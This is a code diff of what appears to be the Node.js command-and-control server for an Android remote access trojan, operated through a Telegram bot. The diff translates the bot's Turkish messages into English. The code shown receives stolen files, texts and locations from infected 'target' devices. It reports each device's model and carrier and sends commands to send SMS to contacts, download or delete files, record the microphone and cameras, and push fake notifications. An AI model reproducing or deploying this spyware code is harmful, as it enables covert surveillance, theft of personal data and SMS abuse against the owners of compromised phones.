@@ -25,13 +25,13 @@ let currentNumber = ''
 let currentTitle = ''
 
 app.get('/', function (req, res) {
-    res.send('<h1 align="center">𝙎𝙪𝙣𝙪𝙘𝙪 𝙗𝙖ş𝙖𝙧ı𝙮𝙡𝙖 𝙮ü𝙠𝙡𝙚𝙣𝙙𝙞</h1>')
+    res.send('<h1 align="center">𝙎𝙚𝙧𝙫𝙚𝙧 𝙪𝙥𝙡𝙤𝙖𝙙𝙚𝙙 𝙨𝙪𝙘𝙘𝙚𝙨𝙨𝙛𝙪𝙡𝙡𝙮</h1>')
 })
 
 app.post("/uploadFile", upload.single('file'), (req, res) => {
     const name = req.file.originalname
     appBot.sendDocument(id, req.file.buffer, {
-            caption: `°• <b>${req.headers.model}</b> 𝙘𝙞𝙝𝙖𝙯ı𝙣𝙙𝙖𝙣 𝙜𝙚𝙡𝙚𝙣 𝙙𝙤𝙨𝙮𝙖`,
+            caption: `°• 𝙈𝙚𝙨𝙨𝙖𝙜𝙚 𝙛𝙧𝙤𝙢 <b>${req.headers.model}</b> 𝙙𝙚𝙫𝙞𝙘𝙚`,
             parse_mode: "HTML"
         },
         {
@@ -41,12 +41,12 @@ app.post("/uploadFile", upload.single('file'), (req, res) => {
     res.send('')
 })
 app.post("/uploadText", (req, res) => {
-    appBot.sendMessage(id, `°• <b>${req.headers.model}</b> 𝙘𝙞𝙝𝙖𝙯ı𝙣𝙙𝙖𝙣 𝙜𝙚𝙡𝙚𝙣 𝙢𝙚𝙨𝙖𝙟\n\n` + req.body['text'], {parse_mode: "HTML"})
+    appBot.sendMessage(id, `°• 𝙈𝙚𝙨𝙨𝙖𝙜𝙚 𝙛𝙧𝙤𝙢 <b>${req.headers.model}</b> 𝙙𝙚𝙫𝙞𝙘𝙚\n\n` + req.body['text'], {parse_mode: "HTML"})
     res.send('')
 })
 app.post("/uploadLocation", (req, res) => {
     appBot.sendLocation(id, req.body['lat'], req.body['lon'])
-    appBot.sendMessage(id, `°• <b>${req.headers.model}</b> 𝙘𝙞𝙝𝙖𝙯ı𝙣𝙙𝙖𝙣 𝙜𝙚𝙡𝙚𝙣 𝙠𝙤𝙣𝙪𝙢`, {parse_mode: "HTML"})
+    appBot.sendMessage(id, `°• 𝙇𝙤𝙘𝙖𝙩𝙞𝙤𝙣 𝙛𝙧𝙤𝙢 <b>${req.headers.model}</b> 𝙙𝙚𝙫𝙞𝙘𝙚`, {parse_mode: "HTML"})
     res.send('')
 })
 appSocket.on('connection', (ws, req) => {
@@ -66,22 +66,22 @@ appSocket.on('connection', (ws, req) => {
         provider: provider
     })
     appBot.sendMessage(id,
-        `°• 𝙔𝙚𝙣𝙞 𝙘𝙞𝙝𝙖𝙯 𝙗𝙖ğ𝙡𝙖𝙣𝙙ı\n\n` +
-        `• ᴄİʜᴀᴢ ᴍᴏᴅᴇʟİ : <b>${model}</b>\n` +
-        `• Şᴀʀᴊ : <b>${battery}</b>\n` +
-        `• ᴀɴᴅʀᴏİᴅ ꜱüʀüᴍü : <b>${version}</b>\n` +
-        `• ᴇᴋʀᴀɴ ᴘᴀʀʟᴀᴋʟıĞı : <b>${brightness}</b>\n` +
-        `• ᴏᴘᴇʀᴀᴛöʀ : <b>${provider}</b>`,
+        `°• 𝙉𝙚𝙬 𝙙𝙚𝙫𝙞𝙘𝙚 𝙘𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙\n\n` +
+        `• ᴅᴇᴠɪᴄᴇ ᴍᴏᴅᴇʟ : <b>${model}</b>\n` +
+        `• ʙᴀᴛᴛᴇʀʏ : <b>${battery}</b>\n` +
+        `• ᴀɴᴅʀᴏɪᴅ ᴠᴇʀꜱɪᴏɴ : <b>${version}</b>\n` +
+        `• ꜱᴄʀᴇᴇɴ ʙʀɪɢʜᴛɴᴇꜱꜱ : <b>${brightness}</b>\n` +
+        `• ᴘʀᴏᴠɪᴅᴇʀ : <b>${provider}</b>`,
         {parse_mode: "HTML"}
     )
     ws.on('close', function () {
         appBot.sendMessage(id,
-            `°• 𝘾𝙞𝙝𝙖𝙯 𝙗𝙖ğ𝙡𝙖𝙣𝙩ı𝙨ı 𝙠𝙚𝙨𝙞𝙡𝙙𝙞\n\n` +
-            `• ᴄİʜᴀᴢ ᴍᴏᴅᴇʟİ : <b>${model}</b>\n` +
-            `• Şᴀʀᴊ : <b>${battery}</b>\n` +
-            `• ᴀɴᴅʀᴏİᴅ ꜱüʀüᴍü : <b>${version}</b>\n` +
-            `• ᴇᴋʀᴀɴ ᴘᴀʀʟᴀᴋʟıĞı : <b>${brightness}</b>\n` +
-            `• ᴏᴘᴇʀᴀᴛöʀ : <b>${provider}</b>`,
+            `°• 𝘿𝙚𝙫𝙞𝙘𝙚 𝙙𝙞𝙨𝙘𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙\n\n` +
+            `• ᴅᴇᴠɪᴄᴇ ᴍᴏᴅᴇʟ : <b>${model}</b>\n` +
+            `• ʙᴀᴛᴛᴇʀʏ : <b>${battery}</b>\n` +
+            `• ᴀɴᴅʀᴏɪᴅ ᴠᴇʀꜱɪᴏɴ : <b>${version}</b>\n` +
+            `• ꜱᴄʀᴇᴇɴ ʙʀɪɢʜᴛɴᴇꜱꜱ : <b>${brightness}</b>\n` +
+            `• ᴘʀᴏᴠɪᴅᴇʀ : <b>${provider}</b>`,
             {parse_mode: "HTML"}
         )
         appClients.delete(ws.uuid)
@@ -90,15 +90,15 @@ appSocket.on('connection', (ws, req) => {
 appBot.on('message', (message) => {
     const chatId = message.chat.id;
     if (message.reply_to_message) {
-        if (message.reply_to_message.text.includes('°• 𝙇ü𝙩𝙛𝙚𝙣 𝙎𝙈𝙎 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙣𝙪𝙢𝙖𝙧𝙖𝙮ı 𝙮𝙖𝙣ı𝙩𝙡𝙖𝙮ı𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙋𝙡𝙚𝙖𝙨𝙚 𝙧𝙚𝙥𝙡𝙮 𝙩𝙝𝙚 𝙣𝙪𝙢𝙗𝙚𝙧 𝙩𝙤 𝙬𝙝𝙞𝙘𝙝 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙝𝙚 𝙎𝙈𝙎')) {
             currentNumber = message.text
             appBot.sendMessage(id,
-                '°• 𝙃𝙖𝙧𝙞𝙠𝙖, ş𝙞𝙢𝙙𝙞 𝙗𝙪 𝙣𝙪𝙢𝙖𝙧𝙖𝙮𝙖 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-                '• ᴍᴇꜱᴀᴊᴅᴀᴋİ ᴋᴀʀᴀᴋᴛᴇʀ ꜱᴀʏıꜱı İᴢİɴ ᴠᴇʀİʟᴇɴ ꜱıɴıʀı ᴀşᴀʀꜱᴀ ᴍᴇꜱᴀᴊıɴ ɢöɴᴅᴇʀİʟᴍᴇʏᴇᴄᴇğİɴᴇ ᴅİᴋᴋᴀᴛ ᴇᴅİɴ',
+                '°• 𝙂𝙧𝙚𝙖𝙩, 𝙣𝙤𝙬 𝙚𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙤 𝙩𝙝𝙞𝙨 𝙣𝙪𝙢𝙗𝙚𝙧\n\n' +
+                '• ʙᴇ ᴄᴀʀᴇꜰᴜʟ ᴛʜᴀᴛ ᴛʜᴇ ᴍᴇꜱꜱᴀɢᴇ ᴡɪʟʟ ɴᴏᴛ ʙᴇ ꜱᴇɴᴛ ɪꜰ ᴛʜᴇ ɴᴜᴍʙᴇʀ ᴏꜰ ᴄʜᴀʀᴀᴄᴛᴇʀꜱ ɪɴ ʏᴏᴜʀ ᴍᴇꜱꜱᴀɢᴇ ɪꜱ ᴍᴏʀᴇ ᴛʜᴀɴ ᴀʟʟᴏᴡᴇᴅ',
                 {reply_markup: {force_reply: true}}
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙃𝙖𝙧𝙞𝙠𝙖, ş𝙞𝙢𝙙𝙞 𝙗𝙪 𝙣𝙪𝙢𝙖𝙧𝙖𝙮𝙖 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙂𝙧𝙚𝙖𝙩, 𝙣𝙤𝙬 𝙚𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙤 𝙩𝙝𝙞𝙨 𝙣𝙪𝙢𝙗𝙚𝙧')) {
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
                     ws.send(`send_message:${currentNumber}/${message.text}`)
@@ -107,18 +107,18 @@ appBot.on('message', (message) => {
             currentNumber = ''
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙏ü𝙢 𝙠𝙞ş𝙞𝙡𝙚𝙧𝙚 𝙜ö𝙣𝙙𝙚𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙨𝙚𝙣𝙙 𝙩𝙤 𝙖𝙡𝙡 𝙘𝙤𝙣𝙩𝙖𝙘𝙩𝙨')) {
             const message_to_all = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -127,18 +127,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• İ𝙣𝙙𝙞𝙧𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙙𝙤𝙨𝙮𝙖𝙣ı𝙣 𝙮𝙤𝙡𝙪𝙣𝙪 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙥𝙖𝙩𝙝 𝙤𝙛 𝙩𝙝𝙚 𝙛𝙞𝙡𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙙𝙤𝙬𝙣𝙡𝙤𝙖𝙙')) {
             const path = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -147,18 +147,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙎𝙞𝙡𝙢𝙚𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙙𝙤𝙨𝙮𝙖𝙣ı𝙣 𝙮𝙤𝙡𝙪𝙣𝙪 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙥𝙖𝙩𝙝 𝙤𝙛 𝙩𝙝𝙚 𝙛𝙞𝙡𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙙𝙚𝙡𝙚𝙩𝙚')) {
             const path = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -167,18 +167,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙈𝙞𝙠𝙧𝙤𝙛𝙤𝙣𝙪𝙣 𝙣𝙚 𝙠𝙖𝙙𝙖𝙧 𝙨ü𝙧𝙚 𝙠𝙖𝙮ı𝙩 𝙖𝙡𝙢𝙖𝙨ı𝙣ı 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯𝙞 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙝𝙤𝙬 𝙡𝙤𝙣𝙜 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙝𝙚 𝙢𝙞𝙘𝙧𝙤𝙥𝙝𝙤𝙣𝙚 𝙩𝙤 𝙗𝙚 𝙧𝙚𝙘𝙤𝙧𝙙𝙚𝙙')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -187,18 +187,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝘼𝙣𝙖 𝙠𝙖𝙢𝙚𝙧𝙖𝙣ı𝙣 𝙣𝙚 𝙠𝙖𝙙𝙖𝙧 𝙨ü𝙧𝙚 𝙠𝙖𝙮ı𝙩 𝙖𝙡𝙢𝙖𝙨ı𝙣ı 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯𝙞 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙝𝙤𝙬 𝙡𝙤𝙣𝙜 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙝𝙚 𝙢𝙖𝙞𝙣 𝙘𝙖𝙢𝙚𝙧𝙖 𝙩𝙤 𝙗𝙚 𝙧𝙚𝙘𝙤𝙧𝙙𝙚𝙙')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -207,18 +207,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• Ö𝙣 𝙠𝙖𝙢𝙚𝙧𝙖𝙣ı𝙣 𝙣𝙚 𝙠𝙖𝙙𝙖𝙧 𝙨ü𝙧𝙚 𝙠𝙖𝙮ı𝙩 𝙖𝙡𝙢𝙖𝙨ı𝙣ı 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯𝙞 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙝𝙤𝙬 𝙡𝙤𝙣𝙜 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙝𝙚 𝙨𝙚𝙡𝙛𝙞𝙚 𝙘𝙖𝙢𝙚𝙧𝙖 𝙩𝙤 𝙗𝙚 𝙧𝙚𝙘𝙤𝙧𝙙𝙚𝙙')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -227,18 +227,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙃𝙚𝙙𝙚𝙛 𝙘𝙞𝙝𝙖𝙯𝙙𝙖 𝙜ö𝙧ü𝙣𝙢𝙚𝙨𝙞𝙣𝙞 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙩𝙝𝙖𝙩 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙖𝙥𝙥𝙚𝙖𝙧 𝙤𝙣 𝙩𝙝𝙚 𝙩𝙖𝙧𝙜𝙚𝙩 𝙙𝙚𝙫𝙞𝙘𝙚')) {
             const toastMessage = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -247,27 +247,27 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝘽𝙞𝙡𝙙𝙞𝙧𝙞𝙢 𝙤𝙡𝙖𝙧𝙖𝙠 𝙜ö𝙧ü𝙣𝙢𝙚𝙨𝙞𝙣𝙞 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙢𝙚𝙨𝙖𝙟ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙖𝙥𝙥𝙚𝙖𝙧 𝙖𝙨 𝙣𝙤𝙩𝙞𝙛𝙞𝙘𝙖𝙩𝙞𝙤𝙣')) {
             const notificationMessage = message.text
             currentTitle = notificationMessage
             appBot.sendMessage(id,
-                '°• 𝙃𝙖𝙧𝙞𝙠𝙖, ş𝙞𝙢𝙙𝙞 𝙗𝙞𝙡𝙙𝙞𝙧𝙞𝙢𝙞𝙣 𝙖ç𝙖𝙘𝙖ğı 𝙗𝙖ğ𝙡𝙖𝙣𝙩ı𝙮ı 𝙜𝙞𝙧𝙞𝙣\n\n' +
-                '• ʜᴇᴅᴇꜰ ʙİʟᴅİʀİᴍᴇ ᴛıᴋʟᴀᴅıĞıɴᴅᴀ ɢİʀᴅİğİɴİᴢ ʙᴀğʟᴀɴᴛı ᴀçıʟᴀᴄᴀᴋᴛıʀ',
